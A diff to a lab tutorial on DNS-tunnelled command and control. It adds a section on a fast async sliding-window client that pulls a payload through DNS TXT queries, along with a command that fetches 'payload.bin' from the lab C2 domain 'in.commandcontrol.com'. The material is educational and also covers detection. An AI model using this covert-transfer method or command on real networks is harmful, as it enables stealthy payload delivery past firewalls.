@@ -742,6 +742,27 @@ The script queries TXT records sequentially: `0.in.commandcontrol.com`, `1.in.co
 
 This works because DNS TXT records can carry arbitrary text, and the firewall allows DNS traffic. The queries look like normal DNS lookups for subdomains of `in.commandcontrol.com`.
 
+### Going faster: async sliding-window transfer
+
+The sequential script above retrieves one chunk at a time — each step forks a `dig` process, waits for the response, then moves on. This is slow: `dig`'s fork+exec overhead alone costs ~16 ms per chunk, limiting throughput to roughly 10 KB/s.
+
+A much faster approach uses a single Python process with a raw UDP socket and a **sliding window** of 100 queries in flight at once. Responses arrive out of order, but each one carries the chunk index in the DNS qname (e.g. `42.in.commandcontrol.com` → chunk 42), so the client can reassemble them correctly.
+
+![Sequential approach vs async sliding window. The sequential method sends one dig query at a time with fork overhead on each. The async method fires many queries simultaneously over a single UDP socket, with responses arriving out of order and being reassembled by their qname index.](images/async-dns-sequential-vs-async.png)
+
+The sliding window works like TCP flow control: as each response arrives, the window slides forward and a new query is sent immediately. Lost UDP packets are detected by timeout and retried automatically.
+
+![Sliding window flow control detail: the window of 100 in-flight queries slides right as responses come in. Out-of-order responses are placed in a reassembly buffer indexed by chunk number. Lost packets trigger automatic retries.](images/async-dns-sliding-window.png)
+
+To try the fast client on the lab:
+
+```bash
+make client_shell
+python3 /infiltration_dns_client_fast.py in.commandcontrol.com payload.bin
+```
+
+A 10 MB file transfers in about 12 seconds (~860 KB/s) — roughly **80× faster** than the sequential `dig` approach.
+
 ## What you have learned
 
 This lab showed how DNS can be abused as a hidden channel between a malicious implant and a C2 server. It also showed how defenders detect and stop such a channel, with log analysis and DNS response policies. The bonus section demonstrated that DNS can also transfer files, not just commands.
